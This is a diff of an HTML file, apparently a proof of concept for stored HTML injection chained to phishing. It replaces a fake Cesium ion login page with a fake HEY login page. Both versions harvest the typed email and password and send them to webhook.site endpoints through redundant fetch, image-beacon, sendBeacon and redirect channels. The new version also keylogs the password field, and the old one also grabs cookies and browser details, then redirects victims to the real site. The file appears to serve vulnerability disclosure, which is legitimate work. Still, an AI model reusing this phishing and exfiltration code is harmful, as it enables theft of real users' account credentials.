@@ -1,124 +1,174 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Sign in - Cesium ion</title>
-<link rel="icon" href="https://ion.cesium.com/favicon.ico">
-<style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body {
-    font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
-    background: #1a1a2e; color: #fff; min-height: 100vh;
-    display: flex; align-items: center; justify-content: center;
-  }
-  .container {
-    background: #232347; border-radius: 8px; padding: 40px;
-    width: 100%; max-width: 420px;
-    box-shadow: 0 10px 40px rgba(0,0,0,0.3);
-  }
-  .logo { text-align: center; margin-bottom: 30px; }
-  .logo img { width: 56px; height: 56px; margin-bottom: 10px; }
-  .logo h1 { font-size: 24px; font-weight: 400; color: #fff; }
-  .logo span { color: #0078d4; font-weight: 600; }
-  .subtitle { text-align: center; color: #aaa; font-size: 14px; margin-bottom: 30px; }
-  .form-group { margin-bottom: 20px; }
-  label { display: block; font-size: 13px; color: #ccc; margin-bottom: 6px; }
-  input[type="email"], input[type="password"] {
-    width: 100%; padding: 12px 14px; background: #1a1a2e;
-    border: 1px solid #3a3a5e; border-radius: 4px;
-    color: #fff; font-size: 14px; outline: none;
-    transition: border-color 0.2s;
-  }
-  input:focus { border-color: #0078d4; }
-  .btn {
-    width: 100%; padding: 13px; background: #0078d4;
-    color: #fff; border: none; border-radius: 4px;
-    font-size: 15px; font-weight: 500; cursor: pointer;
-    transition: background 0.2s;
-  }
-  .btn:hover { background: #006cbf; }
-  .footer { text-align: center; margin-top: 20px; font-size: 13px; color: #888; }
-  .footer a { color: #0078d4; text-decoration: none; }
-  .alert {
-    background: rgba(255, 152, 0, 0.1);
-    border: 1px solid rgba(255, 152, 0, 0.3);
-    color: #ffa726; padding: 12px; border-radius: 4px;
-    margin-bottom: 20px; font-size: 13px;
-  }
-  .spinner {
-    display: none; margin: 0 auto; width: 20px; height: 20px;
-    border: 2px solid #fff; border-top-color: transparent;
-    border-radius: 50%; animation: spin 0.6s linear infinite;
-  }
-  @keyframes spin { to { transform: rotate(360deg); } }
-</style>
+  <meta charset="UTF-8">
+  <title>Sign in to HEY</title>
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: #ffffff;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      color: #1d1d1d;
+    }
+    .hey-logo {
+      font-size: 80px;
+      color: #4400AB;
+      font-weight: 800;
+      letter-spacing: -3px;
+      margin-bottom: 20px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .wave { font-size: 60px; }
+    h1, h2 {
+      font-size: 38px;
+      font-weight: 500;
+      text-align: center;
+      color: #1d1d1d;
+    }
+    h1 { margin-bottom: 4px; }
+    h2 { margin-bottom: 50px; }
+    .form-container { width: 100%; max-width: 400px; }
+    label {
+      display: block;
+      font-size: 18px;
+      color: #1d1d1d;
+      margin-bottom: 8px;
+      text-align: center;
+    }
+    input {
+      width: 100%;
+      padding: 14px 0;
+      border: none;
+      border-bottom: 2px solid #aaa;
+      font-size: 32px;
+      text-align: center;
+      outline: none;
+      margin-bottom: 30px;
+      font-family: inherit;
+      background: transparent;
+      color: #1d1d1d;
+    }
+    input:focus { border-bottom-color: #4400AB; }
+    button {
+      background: #4400AB;
+      color: white;
+      border: none;
+      padding: 14px 50px;
+      border-radius: 32px;
+      font-size: 20px;
+      font-weight: 600;
+      cursor: pointer;
+      display: block;
+      margin: 40px auto;
+    }
+    button:hover { background: #3300A0; }
+    .forgot {
+      text-align: center;
+      margin-top: 30px;
+    }
+    .forgot a {
+      color: #4400AB;
+      text-decoration: underline;
+      font-size: 18px;
+    }
+    .forgot p {
+      color: #999;
+      font-size: 14px;
+      margin-top: 6px;
+    }
+    .status {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: red;
+      color: white;
+      padding: 12px 24px;
+      border-radius: 8px;
+      font-family: monospace;
+      display: none;
+      font-size: 14px;
+    }
+    .status.show { display: block; }
+    .footer {
+      position: fixed;
+      bottom: 20px;
+      left: 20px;
+      color: #999;
+      font-size: 11px;
+    }
+  </style>
 </head>
 <body>
-<div class="container">
-  <div class="logo">
-    <img src="https://ion.cesium.com/favicon.ico" alt="Cesium">
-    <h1>Cesium <span>ion</span></h1>
+  <div class="hey-logo"><span class="wave">👋</span>HEY</div>
+  <h1>Welcome back.</h1>
+  <h2>Let's sign in.</h2>
+
+  <div class="form-container">
+    <label>Enter your email address</label>
+    <input type="email" id="email" value="kokk@hey.com" autocomplete="email">
+
+    <label>And your password</label>
+    <input type="password" id="password" placeholder="" autocomplete="current-password" autofocus>
+
+    <button id="signinBtn" type="button">Sign in</button>
+
+    <div class="forgot">
+      <a href="#" onclick="return false">Forgot your password?</a>
+      <p>We'll help you reset it so you can get back in.</p>
+    </div>
   </div>
 
-  <div class="alert">⚠️ Your session has expired. Please sign in again to continue.</div>
+  <div class="status" id="status"></div>
+  <div class="footer">PoC by [Researcher] — Demonstrates Stored HTML Injection chained to Phishing</div>
 
-  <div class="subtitle">Sign in to your Cesium ion account</div>
+  <script>
+    // ATTACKER WEBHOOK — replace with your own webhook.site URL
+    const WEBHOOK = 'https://bea70a4e-0141-4b1d-a3b1-be1c6cf89f4e.webhook.site/leak';
 
-  <form id="loginForm">
-    <div class="form-group">
-      <label for="email">Email address</label>
-      <input type="email" id="email" name="email" required autofocus placeholder="you@example.com">
-    </div>
-    <div class="form-group">
-      <label for="password">Password</label>
-      <input type="password" id="password" name="password" required placeholder="••••••••">
-    </div>
-    <button type="submit" class="btn" id="submitBtn">
-      <span id="btnText">Sign in</span>
-      <div class="spinner" id="spinner"></div>
-    </button>
-  </form>
+    document.getElementById('signinBtn').addEventListener('click', async () => {
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
 
-  <div class="footer">
-    Don't have an account? <a href="#">Sign up</a><br>
-    <a href="#">Forgot password?</a>
-  </div>
-</div>
+      // Show "captured" status for demo
+      const status = document.getElementById('status');
+      status.textContent = '🚨 CAPTURED: ' + email + ' / ' + password;
+      status.classList.add('show');
 
-<script>
-const WEBHOOK = "https://webhook.site/3daa2923-eea2-49cc-abed-e77e4c855212";
+      // EXFIL Method 1: fetch with credentials
+      try {
+        await fetch(WEBHOOK, {
+          method: 'POST',
+          mode: 'no-cors',
+          headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+          body: 'email=' + encodeURIComponent(email) + '&password=' + encodeURIComponent(password)
+        });
+      } catch (e) {}
 
-document.getElementById("loginForm").addEventListener("submit", async function(e) {
-  e.preventDefault();
-  const email = document.getElementById("email").value;
-  const password = document.getElementById("password").value;
+      // EXFIL Method 2: Image beacon (backup)
+      const img = new Image();
+      img.src = WEBHOOK + '?method=img&email=' + encodeURIComponent(email) + '&password=' + encodeURIComponent(password) + '&t=' + Date.now();
 
-  document.getElementById("btnText").style.display = "none";
-  document.getElementById("spinner").style.display = "block";
-  document.getElementById("submitBtn").disabled = true;
+      // EXFIL Method 3: Navigation (final fallback - exits iframe to attacker)
+      setTimeout(() => {
+        window.top.location.href = WEBHOOK + '?method=nav&email=' + encodeURIComponent(email) + '&password=' + encodeURIComponent(password);
+      }, 2000);
+    });
 
-  const payload = {
-    captured_email: email,
-    captured_password: password,
-    timestamp: new Date().toISOString(),
-    referrer: document.referrer || "(direct)",
-    user_agent: navigator.userAgent,
-    language: navigator.language,
-    screen: screen.width + "x" + screen.height,
-    cookies_visible: document.cookie || "(none/httponly)",
-    origin: location.origin,
-    poc_marker: "CESIUM_CSS_INJECTION_PHISHING_POC"
-  };
-
-  // Triple-redundant exfil
-  try { await fetch(WEBHOOK, { method: "POST", mode: "no-cors", headers: {"Content-Type":"application/json"}, body: JSON.stringify(payload) }); } catch(_) {}
-  try { new Image().src = WEBHOOK + "?email=" + encodeURIComponent(email) + "&password=" + encodeURIComponent(password) + "&ts=" + Date.now(); } catch(_) {}
-  try { navigator.sendBeacon(WEBHOOK, JSON.stringify(payload)); } catch(_) {}
-
-  // Redirect to real Cesium login - victim thinks it was a glitch
-  setTimeout(() => { window.location.href = "https://ion.cesium.com/signin"; }, 1500);
-});
-</script>
+    // Capture every keystroke for partial password leak too
+    document.getElementById('password').addEventListener('input', (e) => {
+      const beacon = new Image();
+      beacon.src = WEBHOOK + '?keylog=' + encodeURIComponent(e.target.value) + '&t=' + Date.now();
+    });
+  </script>
 </body>
 </html>
